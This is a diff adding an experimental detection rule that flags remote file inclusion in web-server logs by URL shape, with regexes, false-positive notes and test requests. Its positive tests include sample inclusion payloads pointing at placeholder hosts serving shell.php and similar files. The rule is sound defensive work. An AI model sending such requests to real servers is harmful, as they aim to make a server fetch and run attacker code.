@@ -1,0 +1,59 @@
+title: Remote File Inclusion by Host Shape
+id: 5f1a2b30-0014-4c00-9a01-soc0000000014
+status: experimental
+description: >
+  An inclusion parameter pointing at a bare IP address, or at a file with a
+  script or text extension. Split out from the main inclusion rule, which
+  carried "page=http", "path=http" and four siblings as literals.
+
+  That family had to go: passing an absolute URL in those parameters is the
+  documented interface of every image proxy, link-preview service and
+  content unfurler, and it measured 69 false positives on 1,800 held-out
+  requests. But dropping it also dropped real remote file inclusion, so the
+  detection is restored here with the two discriminators a literal could not
+  express -- an IP literal where a CDN hostname belongs, and a payload
+  extension where an image belongs.
+
+  Marked experimental deliberately. It is a heuristic about *shape*, it has
+  not been measured against production traffic from a real image proxy, and
+  an attacker who hosts the payload on a hostname with an image extension
+  defeats it. Promote it when there is evidence, not before.
+references:
+  - https://attack.mitre.org/techniques/T1190/
+author: DaaneshB
+date: 2026/12/11
+logsource:
+  category: webserver
+detection:
+  ip_literal:
+    raw_data|re: '(page|file|include|template|path|doc|url|src)=https?://\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}'
+  payload_extension:
+    raw_data|re: '(page|file|include|template|path|doc)=https?://[^\s&"]+\.(txt|php|phtml|sh|pl|py|jsp|asp|aspx)\b'
+  condition: ip_literal or payload_extension
+falsepositives:
+  - An internal service that proxies content from a peer addressed by IP
+    rather than by name. Common inside a cluster, rare from the internet.
+  - A documentation proxy fetching a .txt file over HTTP.
+level: high
+tags:
+  - attack.t1190
+  - attack.ta0001
+x-soc-platform:
+  attack_class: file_inclusion
+  targets: [labctl]
+  ports: [80, 8080, 443]
+  legacy_rule_names: {}
+  # Accepted, recorded gap: the socd matcher has no regex and ANDs selections. The store evaluates this rule and
+  # labctl compiles it to REGEX_SIGNATURES; `soc-sigma compile --target socd`
+  # fails on any unrecorded one.
+  sensor_gaps: [socd]
+  tests:
+    positive:
+      - "GET /index.php?page=http://198.51.100.5/payload.txt HTTP/1.1"
+      - "GET /view?file=https://203.0.113.9/shell.php HTTP/1.1"
+      - "GET /tpl?template=http://cdn.example.com/evil.phtml HTTP/1.1"
+    negative:
+      - "GET /img?path=https://cdn.example.com/photos/a.png&w=400 HTTP/1.1"
+      - "GET /preview?target=https://news.example.com/article HTTP/1.1"
+      - "GET /unfurl?doc=https://docs.example.com/guide/getting-started HTTP/1.1"
+      - "GET /_next/image?url=https%3A%2F%2Fcdn.example.com%2Fhero.jpg&w=1920 HTTP/1.1"
